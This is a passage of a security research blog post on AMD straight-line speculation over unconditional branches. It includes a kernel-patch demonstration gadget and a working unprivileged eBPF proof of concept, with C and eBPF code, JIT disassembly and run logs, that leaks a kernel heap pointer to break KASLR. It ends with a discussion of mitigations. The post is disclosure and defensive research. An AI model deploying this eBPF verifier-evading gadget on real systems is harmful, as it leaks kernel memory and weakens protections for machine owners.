+"**\*The LS unit supports store-to-load forwarding (STLF) when there is an older store that contains all of the load's bytes**, and the store's data has been produced and is available in the store queue. The load does not require any particular alignment relative to the store or to the 64B load alignment boundary as long as it is fully contained within the store. **The processor uses address bits 11:0 to determine STLF eligibility**. Avoid having multiple stores with the same 11:0 address bits, but to different addresses (different 47:12 bits) in-flight simultaneously where a load may need STLF from one of them. **Loads that follow stores to similar address space should use the same registers and accesses should be grouped closely together**, avoiding intervening modifications or writes to the base or index register used by the store and load when possible. Also, minimize displacement values such that the range will fit within 8 bits when possible.\*""
+
+It essentially means that whenever data is available in the store queue, produced by an earlier store operation (even speculative), the following memory load which fulfills STLF-eligibility requirement (same memory address bits 11:0 between the load and store) will get the data. In addition, as I observed, it will get the data quick enough to still be able to provide it to the following uops within the SLS speculative window.
+
+This means that the secret data does not have to be in the GPR for the potential SLS gadget to be able to leak it. It can also be obtained from the store queue, when an SLS gadget contains an STLF-eligible memory load.
+
+This slightly extends the somewhat limited capability of the unconditional branch based SLS gadgets.
+
+### What do we know about the speculative window so far?
+
+To summarize, this is what we know about the unconditional branch SLS speculation window:
+
+- up to 8 simple and short (up to 16 bytes) x86 instructions can be speculatively executed
+  - in practice: 4-5 short x86 instructions that do not compete for execution units
+- up to 2 memory loads can be executed speculatively
+  - the loads (even pre-cached) cannot provide data to the following uops in time
+  - the loads do get scheduled and can leave traces in cache hierarchy
+- STLF-eligible memory loads can provide data to the following uops if there was an earlier store
+
+Given the above, constructing a full Spectre v1 gadget is not possible with this type of SLS. It is, however, possible to construct an information leaking gadget as soon as secret data is available in registers or has been previously stored to a gadget-accessible memory address.
+
+## It's all nice, but what can you really do with it?
+
+With the limitations of the unconditional branch SLS imposed on code gadgets, it is rather difficult to find and exploit existing code constructs fulfilling all the requirements. Nevertheless, due to the ubiquitous nature of the unconditional branches (especially `CALL` instructions) in large code bases like the Linux kernel, the existence of such gadgets cannot be ruled out. Whenever such a gadget is identified, it might be easily exploitable on AMD CPUs because of the simple way to trigger SLS on unconditional branches on these processors (BTB flushing).
+
+Here, I will discuss and exploit a fake gadget I manually constructed in the Linux kernel for the sake of demonstration. I hope this helps in visualizing the potential structure of such gadgets in existing binary code and increases awareness for those inspecting the code.
+
+For this PoC, I will manually insert a seemingly benign code construct that can be executed without errors on any workload and does not have relevant architectural side-effects. For the exercise, I will use an otherwise unmodified vanilla 5.15 Linux kernel and create a user-land program exploiting the SLS gadget.
+
+In order to demonstrate the abuse of the STLF feature by a SLS gadget, I will have the kernel code storing a "secret" 8 bytes into a stack variable, followed by an `SFENCE` and `LFENCE` instruction sequence. The storing part is the only architecturally executed code. The actual SLS gadget code never executes architecturally, because of the direct unconditional jump instruction ignoring it.
+
+I chose to augment a `readlinkat()` system call handler with the following code:
+
+``` diff
+--- a/fs/stat.c
++++ b/fs/stat.c
+@@ -461,6 +461,22 @@ static int do_readlinkat(int dfd, const char __user *pathname,
+                        goto retry;
+                }
+        }
++
++       asm goto (
++               "mov $0x4141414141414141, %%rbx\n"
++               "mov %%rbx, (%0)\n"
++               "sfence\n"
++               "lfence\n"
++               ".align 64\n"
++               "jmp %l[end]\n"
++               "mov (%0), %%rbx\n"
++               "and %1, %%rbx\n"
++               "add %2, %%rbx\n"
++               "mov (%%rbx), %%ebx\n"
++               :: "r" (&path), "r" (1UL << bufsiz), "r" (buf)
++               : "rbx", "memory"
++               : end);
++end:
+        return error;
+ }
+```
+
+The handler can be invoked by the `readlinkat()` system call and conveniently allows to directly pass two parameters from the user to the kernel:
+
+1.  Cache oracle address (via `buf` paramater)
+2.  Bit or byte of the secret to be leaked (via `bufsiz` parameter)
+
+The first part of the code performs the "secret" data store into a stack variable:
+
+``` diff
++               "mov $0x4141414141414141, %%rbx\n"   ; generate fake secret data
++               "mov %%rbx, (%0)\n"                  ; store the secret data into a stack variable
++               "sfence\n"                           ; memory store barrier
++               "lfence\n"                           ; memory load and op. dispatch barrier
+```
+
+Notice, the `SFENCE` and `LFENCE` instruction acting as memory ordering and speculative execution barriers. The store does occur architecturally, before the SLS gadget has a chance to execute.
+
+The gadget introduces a cache line aligned direct unconditional branch:
+
+``` diff
++               ".align 64\n"
++               "jmp %l[end]\n"
+```
+
+Which guarantees that the following code never executes architecturally:
+
+``` diff
++               "mov (%0), %%rbx\n"       ; load the secret data from store queue using STLF
++               "and %1, %%rbx\n"         ; cut out a single bit from the secret using a mask derived from bufsiz parameter
++               "add %2, %%rbx\n"         ; add the resulting bit to the address of the cache oracle cache line
++               "mov (%%rbx), %%ebx\n"    ; touch the cache oracle cache line
+```
+
+Despite the memory ordering and serialization instructions, STLF can still occur, supplying data to the SLS gadget. In fact, the main reason why I placed the `SFENCE` and `LFENCE` serializing instructions in front of the SLS gadget in the above PoC was to demonstrate how easy it might be to fall into a false sense of security by placing such instructions carelessly. STLF, for example, can "bypass" the serialization and memory store ordering instructions and still supply data to gadgets. Naturally, such SLS gadgets also work perfectly fine without the memory and serialization barrier instructions.
+
+The SLS gadget only detects 0 bits (as in, non-1 in a binary sense) of the secret and transmits their occurrence via the cache oracle covert channel. It is able to reliably leak bits 6 to 47 of the secret data.
+
+For a more detailed description of the cache oracle used in this SLS gadget, please see the previous blog article, section: "*It's all nice, but what can you really do with it?*", where I use and explain the very same method.
+
+The user-land program I used to exploit the SLS gadgets looked like this:
+
+``` c
+cache_line_t *cl = &channel.lines[CACHE_LINE1];
+
+/* Calculate the average cache access baseline */
+baseline = cache_channel_baseline(cl);
+
+uint64_t result = 0, old_result = 0;
+
+while (1) {
+    for (unsigned char bit = 6; bit < 48; bit++ ) {
+        flusher();
+        clflush(cl);
+        mfence();
+
+        readlinkat(AT_FDCWD, ".", (char *) cl, bit);
+
+        int oracle = cache_channel_measure_bit(cl, baseline);
+        if (oracle == ZERO)
+            result |= (1UL << bit);
+
+        if (result != old_result) {
+            printf("Result: %016lx\n", result ^ 0x0000ffffffffffc0);
+            old_result = result;
+        }
+    }
+}
+```
+
+The `flusher()` is the exact same routine as the `flush_btb` macro from the above experiments:
+
+``` c
+asm volatile (
+    ".align 64\n    "
+    ".rept 8192\n   "
+    "    jmp 1f\n   "
+    "    .rept 30\n "
+    "        nop\n  "
+    "    .endr\n    "
+    "1:  jmp 2f\n   "
+    "    .rept 29\n "
+    "        nop\n  "
+    "    .endr\n    "
+    "2:  nop\n      "
+    ".endr\n        "
+);
+```
+
+The PoC flushes the cache oracle cache line out of the cache hierarchy and invokes the `readlinkat` system call with an arbitrary `pathname` parameter, cache line `cl` as the `buf` parameter and a bit number as the `bufsiz` parameter. Next, cache line `cl` access latency is measured and in case of it being touched by the SLS gadget (access time below the baseline), secret data bit is 0 at the specified bit position. The procedure is repeated for all bits 6 to 47.
+
+To simplify the creation of the cache oracle, I disabled the `SMAP` feature in order to allow the kernel to directly access user-land memory.
+
+I ran this PoC with a single logical CPU affinity on the following AMD CPU:
+
+``` bash
+CPU family:                      23
+Model:                           96
+Model name:                      AMD Ryzen 3 4300G with Radeon Graphics
+```
+
+Result:
+
+``` bash
+wipawel@pawel-poc:~$ time taskset -c 2 ./readlink 
+Baseline: 200
+Secret: 4141414141414141
+Result: 0000ffffffffff40
+Result: 0000ffffffefff40
+Result: 0000fdffffefff40
+Result: 0000fdffffeff740
+Result: 0000fddfffeff740
+Result: 0000fddbffeff740
+Result: 0000fddbfbeff740
+Result: 0000fddbfbe7f740
+Result: 0000fd5bfbe7f740
+Result: 0000fd5b7be7f740
+Result: 0000fd5b7be7f540
+Result: 0000fd5b7be7e540
+Result: 0000fd5b7be5e540
+Result: 0000fd5b7be1e540
+Result: 0000fd5b7be1c540
+Result: 0000fd4b7be1c540
+Result: 0000fd437be1c540
+Result: 0000f5437be1c540
+Result: 0000f5437bc1c540
+Result: 0000f5417bc1c540
+Result: 0000f54179c1c540
+Result: 0000f54169c1c540
+Result: 0000e54169c1c540
+Result: 0000c54169c1c540
+Result: 0000c5416941c540
+Result: 0000c5414941c540
+Result: 0000c54149414540
+Result: 0000c54149414140
+Result: 0000c14149414140
+Result: 0000414149414140
+Result: 0000414141414140
+
+real    0m14.620s
+user    0m11.650s
+sys    0m2.875s
+```
+
+This particular PoC example took nearly 15s to leak the 6 bytes of secret data. According to other experiments, the main reason of the slowdown can be attributed to the serializing `LFENCE` instruction (again, added here purely for demonstration purposes) and the sub-optimal BTB flushing scheme. In my experiments without the `LFENCE` I was able to leak the 6 bytes within 1-2 seconds and without STLF (secret data directly in GPR) within 100-500 milliseconds.
+
+In addition, the majority of the runtime is spent on the BTB flushing procedure, whose latency accumulates with the increase of iterations needed to leak bits. Certainly, better BTB flushing schemes can render much better timing results.
+
+Notice, however, how very little was needed for the user-land part of the PoC to exploit the SLS gadget. On AMD CPUs, potentially existing SLS gadgets can be rather easily exploited as soon as a reliable cache oracle can be established.
+
+### I do not see any real gadgets, what else can you do?
+
+Now, let's see if we can somehow create and inject an SLS gadget from an unprivileged user-land program. Naturally, the obvious choice for such effort is almost always the infamous eBPF. I will use the latest stable vanilla Linux kernel version, without any modifications. The Linux kernel's eBPF verifier has received lately several improvements, like for example conditional branch hardening against speculative execution (discussed in our previous blog), but how does it handle direct unconditional branch SLS? Let's find out.
+
+Since Linux kernel version v4.4, unprivileged users can load their eBPF programs into the kernel to facilitate a feature called "socket filtering". Although it is possible to disable this capability at runtime (using the `unprivileged_bpf_disable` system control option), many Linux distributions still (at the time of this writing at least) do not do that by default. This means an unprivileged user can open a network socket (for example to send UDP packets) and attach its own eBPF program that gets executed by the Linux kernel (with its higher privilege) every time data travels via the socket.
+
+Due to the limited capabilities of the SLS gadgets and for the sake of shortening the proof-of-concept demonstration, I will focus on constructing a simple eBPF-injected gadget capable of leaking the lowmem heap kernel memory pointer value of the `BPF_MAP` allocation. Choosing the `BPF_MAP` allocation pointer simplifies the PoC significantly as eBPF programs have easy and direct access to the pointer value. In addition to that, it allows us to easily verify the PoC leak accuracy, by comparing the leaked value to the actual kernel pointer value available in the eBPF program JIT dump (e.g. obtained via the `bpftool` program). The same method can be used to leak any other secret data the eBPF program's register set has access to.
+
+Here is a step-by-step walkthrough of how I implemented this:
+
+First, I open a UDP datagram socket to get a fast mechanism for passing data via the socket and triggering my eBPF program executions:
+
+``` c
+sock = socket(AF_INET, SOCK_DGRAM, IPPROTO_UDP);
+```
+
+Then, I create the usual cache oracle primitives and calculate the cache access latency baseline:
+
+``` c
+cache_line_t *cl;
+
+cache_channel_t *channel = mmap(ADDR_32BIT, sizeof(*channel), PROT_READ, MAP_PRIVATE | MAP_FIXED | MAP_ANONYMOUS, -1, 0);
+if (channel == MAP_FAILED) {
+    printf("Channel mapping failed\n");
+    return 1;
+}
+
+cl = &channel->lines[CACHE_LINE1];
+
+baseline = cache_channel_baseline(cl);
+```
+
+To make things simpler, I chose an arbitrary memory address within the first 4GB of address space (the `ADDR_32BIT`), because most eBPF instructions are limited to 32-bit immediate operands.
+
+Next, I use `libbpf`'s API to create a BPF MAP object of type `BPF_MAP_TYPE_ARRAY` to be used for passing data between the user-land program and the eBPF program in the kernel:
+
+``` c
+#define NUM_ELEMS 6
+
+int key;
+long long value;
+
+map_fd = bpf_create_map(BPF_MAP_TYPE_ARRAY, sizeof(key), sizeof(value), NUM_ELEMS, 0);
+if (map_fd < 0)
+    goto error;
+```
+
+The biggest challenge was constructing the kernel pointer leaking SLS gadget that gets accepted by the eBPF verifier. Because the resulting eBPF program must be JIT compiled by the kernel in a way that preserved the functionality of the SLS gadget and must not be accidentally destroyed by the eBPF verifier's optimizations, I had to assemble it manually following the eBPF pseudo-machine code closely. To make this process easier, I used the eBPF instruction mini library from the Linux kernel's `samples/bpf/bpf_insn.h` file. A good description of the eBPF pseudo-machine architecture is available in the Linux kernel's documentation: [[8]](https://www.kernel.org/doc/Documentation/networking/filter.txt).
+
+Here is the actual code I developed:
+
+``` c
+struct bpf_insn prog[] = {
+    /* Load bit position of a secret from the BPF MAP as specified
+     * by the user-land counterpart.
+     *
+     * To do so, call the BPF_FUNC_map_lookup_elem eBPF helper function.
+     */
+
+    /* Store key index parameter on the eBPF stack */
+    BPF_MOV64_IMM(BPF_REG_0, 1),
+    BPF_STX_MEM(BPF_W, BPF_REG_10, BPF_REG_0, -24),
+
+    /* Set first parameter of the helper function to the BPF map file descriptor. */
+    BPF_LD_MAP_FD(BPF_REG_1, map_fd),
+
+    /* Set second parameter of the helper function to the key index stack address. */
+    BPF_MOV64_REG(BPF_REG_2, BPF_REG_10),
+    BPF_ALU64_IMM(BPF_ADD, BPF_REG_2, -24),
+
+    /* Call the helper function to load the value. */  
+    BPF_RAW_INSN(BPF_JMP | BPF_CALL, 0, 0, 0, BPF_FUNC_map_lookup_elem),
+
+    /* Initialize r9 register content to 0. */
+    BPF_MOV64_IMM(BPF_REG_9, 0),
+
+    /* Check if the helper function returned NULL. */
+    BPF_JMP_IMM(BPF_JEQ, BPF_REG_0, 0, 1),
+
+    /* Load bit position value into r9 register. */
+    BPF_LDX_MEM(BPF_W, BPF_REG_9, BPF_REG_0, 0),
+
+    /* ----------------------------------------------------------------------------- */
+
+    /* Prepare secret's bit position bitmask. */
+    BPF_MOV64_REG(BPF_REG_4, BPF_REG_9),
+    BPF_MOV64_IMM(BPF_REG_7, 0x1),
+    BPF_ALU64_REG(BPF_LSH, BPF_REG_7, BPF_REG_4),
+    BPF_MOV64_REG(BPF_REG_4, BPF_REG_7),
+
+    /* Use the r6 eBPF register as a pointer to the cache oracle cache line
+     * Notice that the BPF_MOV64_IMM instruction accepts only 32-bit immediates.
+     */ 
+    BPF_MOV64_IMM(BPF_REG_6, (uint32_t) (uint64_t) cl),
+
+    /* Set the r1 eBPF register to an integer value.
+     * This is needed to satisfy eBPF verifier airthmetic operations requirement
+     */
+    BPF_MOV64_REG(BPF_REG_1, BPF_REG_7),
+
+    /* A never-taken conditional branch.
+     * r9 is in range [6; 48)
+     * if (r9 >= 0x200000)
+     *   jump over next 5 instructions
+     *
+     * It is needed to satisfy eBPF verifier unreachable instructions requirement
+     * (i.e. create a control flow path beyond the direct unconditional branch).
+     * I use r9, because it was first set to a dynamic value received from
+     * the BPF map. Hence, the eBPF verifier does not do full reasoning
+     * about the r9 value ranges and does not optimize the branch out.
+     */
+    BPF_JMP_IMM(BPF_JGE, BPF_REG_9, 0x200000, 5), -------------------------+
+                                                                           |
+    /* Use the r0 eBPF register as a pointer onto the eBPF stack location. |
+     * The exact location does not matter, as long as it is valid.         |
+     */                                                                    |
+    BPF_MOV64_REG(BPF_REG_0, BPF_REG_10),                                  |
+    BPF_ALU64_IMM(BPF_ADD, BPF_REG_0, -24),                                |
+                                                                           |
+    /* Move a secret (kernel memory pointer) into r1 */                    |
+    BPF_LD_MAP_FD(BPF_REG_1, map_fd),                                      |
+                                                                           |
+    /* A direct unconditional branch to a memory load from eBPF stack.     |
+     * The following code should never execute architecturally given       |
+     * the r9 register value range.                                        |
+     */                                                                    |
++-- BPF_RAW_INSN(BPF_JMP, 0, 0, 4, 0),                                     |
+|                                                                          |
+|   /* Apply bit position bitmask to the secret */                         |
+|   BPF_ALU64_REG(BPF_AND, BPF_REG_1, BPF_REG_4), <------------------------+
+|
+|   /* Add cache oracle cache line address to the bit value */
+|   BPF_ALU64_REG(BPF_ADD, BPF_REG_6, BPF_REG_1),
+|
+|   /* Move cache oracle cache line address to r0 */
+|   BPF_MOV64_REG(BPF_REG_0, BPF_REG_6),
+|   
+|   /* Second direct unconditional branch.
+|    * It is needed to satisfy the eBPF verifier requirements.
+|    */
+|   BPF_RAW_INSN(BPF_JMP, 0, 0, 1, 0), ------------------------------------+
+|                                                                          |
+|   /* Touch cache oracle cache line in order to transmit the secret's bit |
+|    * of information encoded in the address stored in r0 register.        |
+|    */                                                                    |
++-> BPF_LDX_MEM(BPF_W, BPF_REG_1, BPF_REG_0, 0),                           |
+                                                                           |
+    /* Set return value to 0 and exit the program. */                      |
+    BPF_MOV64_IMM(BPF_REG_0, 0x0), <---------------------------------------+
+    BPF_EXIT_INSN(),
+};
+
+size_t insns_cnt = sizeof(prog) / sizeof(struct bpf_insn);
+```
+
+The resulting x86 assembly code, after eBPF JIT compilation looks like this:
+
+``` x86asm
+; Function prologue  
+   0:    nopl   0x0(%rax,%rax,1)
+   5:    xchg   %ax,%ax
+   7:    push   %rbp
+   8:    mov    %rsp,%rbp
+   b:    sub    $0x18,%rsp
+  12:    push   %rbx
+  13:    push   %r13
+  15:    push   %r15
+
+; Load bit position of a secret from the BPF map  
+  17:    mov    $0x1,%eax
+  1c:    mov    %eax,-0x18(%rbp)
+  1f:    lfence 
+  22:    movabs $0xffff9f16c2ee7600,%rdi
+  2c:    mov    %rbp,%rsi
+  2f:    add    $0xffffffffffffffe8,%rsi
+  33:    add    $0x110,%rdi
+  3a:    mov    0x0(%rsi),%eax
+  3d:    cmp    $0x6,%rax
+  41:    jae    0x000000000000004f
+  43:    and    $0x7,%eax
+  46:    shl    $0x3,%rax
+  4a:    add    %rdi,%rax
+  4d:    jmp    0x0000000000000051
+  4f:    xor    %eax,%eax
+  51:    xor    %r15d,%r15d
+  54:    test   %rax,%rax
+  57:    je     0x000000000000005d
+  59:    mov    0x0(%rax),%r15d
+
+; Bit position bitmask calculation
+  5d:    mov    %r15,%rcx
+  60:    mov    $0x1,%r13d
+  66:    shl    %cl,%r13
+  69:    mov    %r13,%rcx
+
+; Cache oracle cache line address stored in %rbx  
+  6c:    mov    $0x400f80,%ebx
+
+; Moving an integer value into %rdi to satisfy eBPF verifier arithmetic operations requirement
+  71:    mov    %r13,%rdi
+
+; A conditional never taken branch to satisfy eBPF verifier unreachable instructions requirement
+  74:    cmp    $0x200000,%r15
+  7b:    jae    0x0000000000000090
+  7d:    mov    %rbp,%rax
+  80:    add    $0xffffffffffffffe8,%rax
+
+; Kernel memory pointer (secret) transfered to a GPR
+  84:    movabs $0xffff9f16c2ee7600,%rdi
+
+; First direct unconditional branch
+  8e:    jmp    0x000000000000009b        -+
+  90:    and    %rcx,%rdi                  |
+  93:    add    %rdi,%rbx                  |
+  96:    mov    %rbx,%rax                  |
+                                           |
+; Second direct unconditional branch       +- 0x9e - 0x8e = 0x10 (16 bytes)
+  99:    jmp    0x000000000000009e         |
+  9b:    mov    0x0(%rax),%edi             |
+                                           |
+; Return value setting                     |
+  9e:    xor    %eax,%eax                 -+
+
+; Function epilogue
+  a0:    pop    %r15
+  a2:    pop    %r13
+  a4:    pop    %rbx
+  a5:    leaveq 
+  a6:    retq
+```
+
+The core of the eBPF injected SLS gadget is similar to the fake gadget I used in the previous example. In order to trick the eBPF verifier into accepting the eBPF program, I had to use two direct unconditional branches and a single never taken conditional branch to enable all control flow execution paths (the eBPF verifier rejects unprivileged programs with loops and unreachable basic blocks). This imposed the need to trigger SLS upon two closely placed unconditional branches, which happens nearly automatically when the BTB flushing method is used. The conditional branch is effectively never taken, because its condition is never true for the range of values supplied to the `r9` register. In addition, because the `r9` register values are dynamically provided to the eBPF program, the static eBPF verifier cannot assume any maximum or minimum values of `r9` and cannot optimize out the conditional branch. Even though the conditional branch is (effectively) never taken, it enables a potential control flow into the basic block following the first unconditional branch. The first unconditional branch enables potential control flow into the second unconditional branch's basic block. Neither of the basic blocks however execute architecturally when the conditional branch remains not taken. The eBPF verifier on the other hand considers all basic blocks as reachable and therefore accepts the program.
+
+When the SLS occurs on both of the unconditional branches. the resulting speculatively executed code looks as follows:
+
+``` x86asm
+; kernel memory pointer stored in %rdi
+movabs $0xffff9f16c2ee7600,%rdi
+
+; bit position bitmask applied to the secret
+and    %rcx,%rdi
+
+; cache oracle cache line memory access scheduled
+add    %rdi,%rbx                  
+mov    %rbx,%rax                  
+mov    0x0(%rax),%edi
+```
+
+Which is exactly the gadget code I was hoping to execute.
+
+After the eBPF program work is done, the user-land part of the exploit can be built.
+
+I used `libbpf`'s wrapper over the `bpf()` system call to load the eBPF program into the kernel:
+
+``` c
+char bpf_log_buf[BPF_LOG_BUF_SIZE];
+
+prog_fd = bpf_load_program(BPF_PROG_TYPE_SOCKET_FILTER, prog, insns_cnt, "GPL", 0, bpf_log_buf, BPF_LOG_BUF_SIZE);
+if (prog_fd < 0) {
+    printf("LOG:\n%s", bpf_log_buf);
+    return 1;
+}
+```
+
+Conveniently, when a program cannot be loaded for whatever reason (for example: program gets rejected by the eBPF verifier), `bpf_log_buf` will contain a very detailed explanation of the problem, including the eBPF pseudo-code listing.
+
+A successfully loaded eBPF program can be attached to the UDP socket with the following system call:
+
+``` c
+if (setsockopt(sock, SOL_SOCKET, SO_ATTACH_BPF, &prog_fd, sizeof(prog_fd)) < 0)
+    goto error;
+```
+
+To trigger execution of the eBPF program in the kernel, we can simply transmit some bogus UDP packets via the socket:
+
+``` c
+struct sockaddr_in si_me = {0};
+char buf[8] = {0x90};
+
+si_me.sin_family = AF_INET;
+si_me.sin_port = htons(BOGUS_PORT);
+si_me.sin_addr.s_addr = inet_addr("127.0.0.1"); 
+
+sendto(sock, buf, sizeof(buf), 0, (struct sockaddr *) &si_me, sizeof(si_me));
+```
+
+The rest of the user-land program implementing the main loop leaking the pointer can look like this:
+
+``` c
+uint64_t result = 0, old_result = 0;
+int key = 1
+
+while(1) {
+    for (long long bit_pos = 6; bit_pos < 48; bit_pos++ ) {
+        /* pass secret's bit position to be leaked via BPF map */
+        bpf_map_update_elem(map_fd, &key, &bit_pos, BPF_ANY);
+
+        flusher();
+        clflush(cl);
+        mfence();
+
+        /* trigger the eBPF program execution */
+        sendto(sock, buf, sizeof(buf), 0, (struct sockaddr *) &si_me, sizeof(si_me));
+
+        int oracle = cache_channel_measure_bit(cl, baseline);
+        if (oracle == ZERO)
+            result |= ((uint64_t) 1 << bit_pos);
+
+        if(result != old_result) {
+            printf("Result: %016lx\n", result ^ 0xffffffffffffffc0);
+            old_result = result;
+        }
+    }
+}
+```
+
+where `flusher()` is the exact same routine as before:
+
+``` c
+asm volatile (
+    ".align 64\n    "
+    ".rept 8192\n   "
+    "    jmp 1f\n   "
+    "    .rept 30\n "
+    "        nop\n  "
+    "    .endr\n    "
+    "1:  jmp 2f\n   "
+    "    .rept 29\n "
+    "        nop\n  "
+    "    .endr\n    "
+    "2:  nop\n      "
+    ".endr\n        "
+);
+```
+
+The very same cache oracle mechanism as before is used here. Even though the cache oracle can only leak bits 6 to 47 of the secret, it is no problem at all. We already know the value of bits 48 and above for a canonical kernel memory pointer (all set to 1). Also, for breaking KASLR, we do not care about bits 0 to 5.
+
+I ran this PoC in a virtualized environment with pinned vCPUs on the following AMD CPU:
+
+``` bash
+CPU family:          23
+Model:               1
+Model name:          AMD EPYC 7601 32-Core Processor
+```
+
+Example results:
+
+``` bash
+wipawel@pawel-poc:~$ time taskset -c 2 ./ebpf_poc
+Baseline: 155
+Result: 0xfffffffffffffec0
+Result: 0xffffff7ffffffec0
+Result: 0xffffff7ffffffe40
+Result: 0xffffff7ffffff640
+Result: 0xffffff7ffffef640
+Result: 0xffffff7ffefef640
+Result: 0xffffdf7ffefef640
+Result: 0xffffdf77fefef640
+Result: 0xffffdf76fefef640
+Result: 0xffffdf56fefef640
+Result: 0xffffdf56fefe7640
+Result: 0xffffdf56f6fe7640
+Result: 0xffffdf16f6fe7640
+Result: 0xffff9f16f6fe7640
+Result: 0xffff9f16f6ee7640
+Result: 0xffff9f16f2ee7640
+Result: 0xffff9f16f2ee7600
+Result: 0xffff9f16e2ee7600
+Result: 0xffff9f16c2ee7600
+
+real    0m0.041s
+user    0m0.022s
+sys    0m0.019s
+```
+
+As you can see, the kernel memory pointer is quickly and 100% reliably rendered for us by exploiting the SLS gadget injected via eBPF.
+
+What might be a little surprising is the speed of leaking the pointer. After all, there is rather heavy BTB flushing going on and a UDP packet sent asynchronously triggering eBPF program execution in the kernel that comes with non-negligible context switch overhead.
+
+According to my experiments, the crucial component allowing to achieve such bandwidth is the right alignment of the unconditional branches. Ideally, the first branch should be aligned at the beginning of a cache line. Secondly, the cache oracle has much fewer bits to leak with the example address above. The cache oracle detects and leaks 0 bits. Therefore, the fewer 0 bits in the secret, the fewer iterations of the loop in needed to leak the entire secret. In the previous example we were leaking `0x4141414141414141` secret data, which in binary looks like this: `100000101000001010000010100000101000001010000010100000101000001`. This requires at least 47 successful loop iterations to leak the entire 8 bytes. Whereas, with the kernel memory pointer `0xffff9f16c2ee7600` (binary: `1111111111111111100111110001011011000010111011100111011000000000`), we only need 25 iterations for the entire 8 bytes. The BTB flushing overhead also accumulates accordingly.
+
+## What are the AMD-recommended SLS mitigations?
+
+The mitigations for SLS are two-fold:
+
+1.  mitigations for direct and indirect `JMP` and `RET` instructions
+2.  mitigations for direct and indirect `CALL` instructions
+
+The obvious mitigation that automatically comes to mind is placing a serializing instruction (or at least an instruction that kills the SLS speculation window) right after the direct or indirect unconditional branch. This however is effectively only feasible for the first category of the unconditional branches (`JMP`s and `RET`s), because the architectural execution does not have to continue past these instructions. Placing an `LFENCE` (three-byte opcode), `UD2` (two-byte opcode) or an `INT3` (single-byte opcode) is a readily affordable solution, because these instructions do not execute architecturally and thereby incur minimal performance penalty. For the same reason, using exception or interrupt-triggering instructions becomes feasible. To optimize for binary space, a shorter instruction (`INT3`) is naturally preferred.
+
+### What about mitigating calls?
+
+The SLS mitigations for `CALL` instructions however are not that simple. The architectural execution resumes right after the `CALL`, when control flow returns from the callee routine. It essentially means that, unlike with `JMP`s and `RET`s, instructions mitigating the SLS for `CALL`s have to execute architecturally as well. Hence, usage of any exception triggering instruction is immediately off the table.
+
+On top of that, while it is possible to use serializing instructions like `LFENCE` to mitigate SLS for `CALL`s, it is not really feasible performance-wise. In almost every code base, `CALL` instructions are ubiquitous and following each of them with a serializing instruction would be disastrous to overall performance.
+
+However, to the best of my knowledge, there have been at least two interesting mitigation proposals for `CALL`s with much lower footprint than `LFENCE`.
+
+The first was suggested by AMD and is based on the observation that the `CALL` instruction is effectively executed as two uops:
+
+1.  push return address onto stack
+2.  direct unconditional jump to the callee routine
+
+The push uop always executes before the direct unconditional jump, which is the subject of the SLS. Therefore, when SLS occurs, the stack pointer and content on the stack is already modified. This allows to detect whether the code following the `CALL` instruction is executed under SLS or not.
+
+Let's take a look at the following example presenting the idea:
+
+``` x86asm
+mov %rsp, %r11    ; save current value of the stack pointer in an available register (if any)
+call $addr        ; the push part of the call modifies the %rsp value
+cmp %r11, %rsp    ; when SLS over the call occurs, the current %rsp value will be different from the one in %r11
+                  ; this allows to detect whether SLS or architectural execution occurs
+```
+
+If there is no free register available for storing the current stack pointer, there is a slightly less efficient method available:
+
+``` x86asm
+push $0           ; push a canary value onto the stack
+call $addr        ; the push part of the call modifies the %rsp value
+cmp $0, (%rsp)    ; when SLS over the call occurs, the current %rsp value does not point at the canary, but the return address
+add $8, %rsp      ; clean the stack
+```
+
+The above mitigation proposal is certainly more efficient than blindly using `LFENCE` everywhere. Especially, when free registers are available, the overhead might be reasonable.
+
+Nevertheless, the mitigation overhead is still not negligible. For one, the space needed by the mitigation is extensive. It also has to be decided, what to do when SLS is detected: execute `LFENCE` or maybe apply `CMOV` instruction restricting memory access range of a gadget?
+
+Perhaps more problematic, this proposal would interact with certain calling conventions like stdcall which pass arguments on the stack and adjust the stack in the callee before return.
+
+For these reasons, Andrew Cooper of Citrix, a well-known Xen hypervisor developer and x86 architecture expert, suggested a much simpler and much more performant mitigation: clearing the callee return value register (`%RAX`) before the `CALL` could be good enough for the majority of the SLS cases.
+
+#### Why much more performant?
+
+Clearing the `%RAX` register can be trivially done by a simple `XOR %RAX, %RAX` or `MOV $0, %RAX` instruction. Both of them have to be executed before the call, but both of them have similar very low execution overhead. The xor variant has a flag setting side-effect, which is not relevant for compiler-generated code before the call and takes two bytes of space. The mov instruction is longer due to the immediate operand encoding, but does not have any side-effects.
+
+#### Why is it enough?
+
+The SLS over a `CALL` can only potentially create an interesting gadget when the following code executes with unmodified values in registers. However, for compiler-generated code, all registers that are clobbered by the callee routine have to be reloaded with values, because from the compiler point of view they are dead. Therefore, compiler emitted code following the `CALL` will first re-set the clobbered registers before using them. Hence, the clobbered registers cannot be potentially abused under SLS.
+
+Registers that are preserved by the callee routine do not change their value before and after the `CALL`, hence the code following the `CALL` will execute also architecturally with the same register values. There is therefore no difference between the SLS and architectural execution of the code; if there are no other issues present in the code (e.g. an existing full Spectre v1 gadget or code bugs), both types of execution should be benign.
+
+This leaves the `CALL` return value register `%RAX` (on x86_64) as the only one worth fixing to a predefined value. Architecturally, the `%RAX` register will likely change its value upon return from the call, hence it should be safe to modify it right before the `CALL` instruction.
+
+With the `%RAX` register value set to a benign value, there should be no potential for SLS gadget existence in the code generated by a sensible compiler.
+
+#### What are the limitations?
+
+The `XOR %RAX, %RAX` mitigation has been proposed with compiler-generated code in mind. For its effectiveness, certain assumptions about the compiler behavior must hold. This is obviously not applicable to inline or external assembly code, where the assumptions have to be manually verified before applying the mitigation.
+
+Another problem is calling convention compatibility. Certain ABIs like `fastcall` or `mregparm(3)` (used by 32-bit Linux kernels) may use the `%RAX` (`%EAX` on 32-bit) register as a callee function input parameter. Calls of such functions cannot be protected with the mitigation as it breaks the ABI.
+
+A similar problem may arise with calls to functions supporting variadic argument lists, where the `%RAX` register may be used as a hidden parameter (in SysV ABI for AMD64 the `%AL` register is used to specify the number of vector registers used).
+
+Last, but not least, the `%RAX` register might not be the only register used for returning values from a function. For example, small structures could be returned in both `%RAX` and `%RDX` registers.
+
+Given the limitations and resulting complications, this mitigation cannot be applied blindly. A careful evaluation of the actual call site context and the callee routine is needed.
+
+## Final remarks
+
